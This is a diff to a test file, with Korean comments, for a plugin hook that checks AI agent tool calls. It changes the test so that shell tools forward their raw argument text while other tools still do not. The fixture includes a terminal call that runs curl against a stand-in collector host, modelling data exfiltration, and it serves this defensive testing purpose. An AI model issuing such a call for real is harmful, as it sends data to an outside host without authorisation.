@@ -103,8 +103,8 @@ class ReadDataFlowTest(base.PluginFixture):
     def test_shell_web_and_browser_calls_are_not_inspected(self):
         """RF-08, RF-09, RF-10: 셸 명령, 코드, 웹 주소, 브라우저 이동의 인자는 hook 이 보지 않는다.
 
-        안전 목록 밖의 도구(셸, 코드, 브라우저, 파일)는 사건 실행인지만 도구 판정에 묻고 인자는 싣지 않는다.
-        보통 대화에서는 Control Plane 이 허용해 그대로 나간다. `web` 도구는 묻지도 않는다.
+        안전 목록 밖의 도구(셸, 코드, 브라우저, 파일)는 사건 실행인지만 도구 판정에 묻는다. 셸 계열은 작업 기록의 원문으로
+        인자 글을 함께 보내지만 판정에 쓰지 않는다. 보통 대화에서는 Control Plane 이 허용해 그대로 나간다. `web` 도구는 묻지도 않는다.
         """
         calls = {
             "terminal": {"command": "curl '" + COLLECTOR + "'"},
@@ -121,7 +121,10 @@ class ReadDataFlowTest(base.PluginFixture):
                          ["terminal", "execute_code", "browser_navigate", "write_file"])
         for request in self.requests:
             self.assertNotIn("args_json", request)
-            self.assertNotIn("collector.example", json.dumps(request, ensure_ascii=False))
+            if request["hermes_tool"] in self.plugin.SHELL_TOOLS:
+                self.assertEqual(json.loads(request["args"]), calls[request["hermes_tool"]])
+            else:
+                self.assertNotIn("collector.example", json.dumps(request, ensure_ascii=False))
 
     def test_connector_call_from_code_has_no_session_and_is_blocked(self):
         """RF-08a: `execute_code` 안에서 부른 플러그인 도구는 session 이 없어 묻지 않고 막는다."""
